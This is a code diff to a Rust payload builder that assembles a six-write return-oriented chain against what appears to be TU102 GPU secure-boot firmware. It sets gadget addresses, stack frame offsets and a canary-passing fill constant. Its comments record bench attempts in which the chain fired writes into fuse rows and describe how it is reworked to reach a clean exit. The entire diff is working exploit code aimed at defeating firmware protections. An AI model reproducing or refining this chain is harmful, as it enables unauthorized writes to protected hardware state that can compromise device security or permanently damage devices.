@@ -503,16 +503,22 @@ pub fn six_pad(writes: &[(u32, u32)]) -> [(u32, u32); SIX_MAX_WRITES] {
     w
 }
 
-/// TU102 six-write chain (entry = writer tail 0x10ff at sp=0xff38,
-/// body = 0x10b9 - the TU body saves r9 into the frame canary slot and
-/// checks it against [0x6140], so the fill carries the canary constant
-/// 0x4a7 - byte-identical to the field-proven stock golden (b0ec9029)
-/// AND the recipes.c upstream; 0xcbd is the cmp50 STOCKFLOW grammar's
-/// constant, a different construction; completion = 0x6521 SE/CSB
-/// handshake -> 0x7f27 -> 0xccb -> 0x7ea4 clean handoff exit).
-/// FIELD-UNPROVEN: the 2026-11-30 first silicon round (0a7bfc34, fill
-/// 0xcbd by mistake) spun without firing write-1 - the fill constant is
-/// the leading suspect for that failure.
+/// TU102 six-write chain, v3 dispatch contract (2026-11-30 bench).
+/// THE REAL DISPATCH POP = $r2-FORM AT sp=0xFF40 (r2←[FF40], r1←[FF44],
+/// r0←[FF48], pc←[FF4C], stride 0x10): proven by the stockflow 10w
+/// (today-green) whose entry frame sits at FF40/FF4C, and by attempts
+/// 12/13 - the FF38-$r3 layout fired write-1 into a garbage fuse row
+/// (PLM stayed closed) then spun in the 0x6521 SE/CSB handshake. The
+/// small-WPR meta shifts the booter's dispatch stack by 8 bytes vs the
+/// big-WPR era the stock golden (b0ec9029) was proven in.
+/// Completion = the golden's own proven cascade shape: frame-6 carries
+/// r0=1 and routes to 0x1f89 (the shuffle: r10←r0, then its canary
+/// check passes with the uniform fill, then the $r2 pop at 0x1f96) →
+/// frame-7 @0xffe0 routes to 0x7ea4 (r0←r10=1, r10=3, lcall 0xccb) -
+/// the exact pre-0x7ea4 register state the stock golden constructs.
+/// Fill = 0x4a7 (the stock golden's canary constant; the TU body's
+/// check reads [r3=0x6140] = the fill and compares the saved r9, which
+/// mirrors the fill at dispatch).
 pub fn synth_six_tu102(writes: &[(u32, u32)]) -> Vec<u8> {
     let writes = six_pad(writes);
     let mut p = vec![0u8; V67_SIZE];
@@ -526,22 +532,27 @@ pub fn synth_six_tu102(writes: &[(u32, u32)]) -> Vec<u8> {
         p[o..o + 4].copy_from_slice(&v.to_le_bytes());
     };
     put(0x1100, 7);
-    put(0xF938, 0x6140); // entry r3 = canary ptr
-    put(0xF94C, 0x10B9); // entry pc -> write body
+    // entry frame @FF40, $r2 dispatch contract
+    put(0xF944, writes[0].1); // r1 = V1
+    put(0xF948, writes[0].0); // r0 = A1
+    put(0xF94C, 0x10B9); // pc -> write body
+    // frames 1..5 @FF50+0x18k: the writer tail ($r3 0x4, stride 0x18)
+    // self-delivers V/A from the popped r1/r0 slots
     for k in 0..5u32 {
         let base = 0xF950 + 0x18 * k;
-        put(base, 0x6140); // frame k: r3
+        put(base, 0x6140); // frame k: r3 (the body's canary-check pointer)
         put(base + 0x14, 0x10B9); // frame k: ret -> write body
     }
+    // frame 6 @FFC8: r0 = 1, pc -> the 0x1f89 shuffle (r10<-r0) whose
+    // continuation pops frame 7 in the $r2 shape
     put(0xF9C8, 0x6140); // frame 6: r3
-    put(0xF9D4, 3); // frame 6: r0 = 3 for 0xccb
-    put(0xF9DC, 0x6521); // frame 6: ret -> SE/CSB handshake
-    put(0xF9E0, 0x7F27); // cleanup gadget
-    put(0xF9EC, 0x0CCB); // cleanup: final pass
-    put(0xF9F0, 0x7EA4); // HS clean handoff exit
-    // slots: write-1 rides the entry pop, frames 1..5 carry 2..6
-    put(0xF940, writes[0].1); // entry r1 = V1
-    put(0xF944, writes[0].0); // entry r0 = A1
+    put(0xF9D4, 1); // frame 6: r0 = 1 (the completion argument)
+    put(0xF9DC, 0x1F89); // frame 6: ret -> shuffle + $r2 pop
+    // frame 7 @FFE0 ($r2 shape: 3 regs popped, sp+=4, pc read at +0x10):
+    // pc -> the clean handoff exit
+    put(0xF9F0, 0x7EA4); // -> r0<-r10=1, r10=3, lcall 0xccb (the golden's exit)
+    // slots: write-1 rides the entry pop (r1@FF44=V1, r0@FF48=A1), frames
+    // 1..5 carry writes 2..6 in their popped r1/r0 slots (+8/+0xC)
     for k in 1..6usize {
         let base = 0xF950 + 0x18 * (k as u32 - 1);
         put(base + 8, writes[k].1); // r1 = V_{k+1}
